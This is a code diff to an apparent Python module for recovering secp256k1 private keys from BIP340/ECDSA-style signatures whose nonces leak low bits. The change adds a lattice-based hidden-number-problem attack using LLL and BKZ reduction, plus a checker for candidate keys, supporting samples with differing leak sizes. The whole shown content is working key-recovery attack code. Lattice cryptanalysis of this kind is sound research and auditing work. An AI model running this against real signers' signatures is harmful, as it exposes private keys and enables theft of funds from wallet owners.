@@ -20,6 +20,9 @@ Public API
 ----------
 - ``load_pairs(path)`` -- read ``(e, s)`` pairs from a text file.
 - ``recover_private_key(pairs, bits, lsb)`` -- one lattice attempt.
+- ``recover_private_key_mixed(pairs_bits, ...)`` -- one lattice attempt
+  with per-sample leak sizes (heterogeneous centered bounds scaled to
+  a common bound per sample).
 - ``recover_with_windows(pairs, ...)`` -- sliding-window attempts over
   a (possibly era-mixed) pair list.
 - ``min_samples_for(bits)`` -- minimum signature count per bit size.
@@ -213,6 +216,86 @@ def verify_candidate(pairs: Sequence[Pair], candidate: int, bits: int,
         elif abs(center_mod(k)) >= bound:
             return False
     return True
+
+
+def verify_candidate_mixed(pairs_bits: Sequence[Tuple[int, int, int]],
+                           candidate: int) -> bool:
+    """Check each ``(e, s, bits)`` sample against its own leak size."""
+    for e, s, bits in pairs_bits:
+        k = (s - e * candidate) % CURVE_N
+        mask = (1 << bits) - 1
+        if (k & mask) and (((-k) % CURVE_N) & mask):
+            return False
+    return True
+
+
+def recover_private_key_mixed(
+        pairs_bits: Sequence[Tuple[int, int, int]],
+        bkz_block: int = 30, bkz_loops: int = 8
+) -> Optional[Tuple[int, int]]:
+    """One signed-lattice attempt with per-sample leaked-bit counts.
+
+    Each item is ``(e, s, bits)``: that sample's nonce low ``bits``
+    bits are zero before BIP340 parity normalization.  Samples are
+    transformed individually (multiply by ``2^-bits``) and scaled by
+    ``2^bits_i`` per sample, so every centered error coordinate is
+    bounded by the common marker ``2^256`` (per-sample bound
+    normalization, cf. arXiv:2612.18307-style heterogeneous HNP).
+    Returns ``(private_key, first_nonce_centered)`` or ``None``.
+    """
+    items = list(pairs_bits)
+    m = len(items)
+    if m < 10:
+        return None
+    info_bits = sum(max(0, bits - 1) for _e, _s, bits in items)
+    if info_bits < 250:
+        print(f"[*] Mixed samples carry ~{info_bits} effective bits "
+              f"(< 250); refusing attempt.")
+        return None
+    data: List[Pair] = []
+    scales: List[int] = []
+    for e_val, s_val, bits in items:
+        inv = pow(2, -bits, CURVE_N)
+        data.append(((e_val * inv) % CURVE_N, (s_val * inv) % CURVE_N))
+        # Per-sample scale 2^bits: error coordinate bound is
+        # scale_i * B_i = 2^256 for every sample (common marker).
+        scales.append(1 << bits)
+    common = 1 << 256
+    dim = m + 2
+    center_d = CURVE_N // 2
+    matrix = IntegerMatrix(dim, dim)
+    for i in range(m):
+        matrix[i, i] = scales[i] * CURVE_N
+    for i, (e_val, _s_val) in enumerate(data):
+        matrix[m, i] = scales[i] * e_val
+    matrix[m, m] = 1
+    for i, (_e_val, s_val) in enumerate(data):
+        matrix[m + 1, i] = scales[i] * s_val
+    matrix[m + 1, m] = center_d
+    matrix[m + 1, dim - 1] = common
+
+    print(f"[*] Signed mixed lattice {dim}x{dim} (m={m}, "
+          f"info~{info_bits} bits, common marker 2^256).")
+    print("[*] Running LLL...")
+    LLL.reduction(matrix)
+    print("[*] Running BKZ...")
+    gso = GSO.Mat(matrix, float_type="mpfr")
+    gso.update_gso()
+    param = BKZ.Param(block_size=bkz_block, max_loops=bkz_loops)
+    BKZ.Reduction(gso, LLL.Reduction(gso), param)()
+    print("[*] BKZ done.")
+    for i in range(dim):
+        if abs(matrix[i, dim - 1]) != common:
+            continue
+        sign = 1 if matrix[i, dim - 1] > 0 else -1
+        candidate = (center_d - sign * matrix[i, m]) % CURVE_N
+        if candidate == 0:
+            continue
+        if not verify_candidate_mixed(items, candidate):
+            continue
+        first_nonce = center_mod(items[0][1] - items[0][0] * candidate)
+        return candidate, first_nonce
+    return None
 
 
 def recover_private_key(pairs: Sequence[Pair], bits: int = 6,
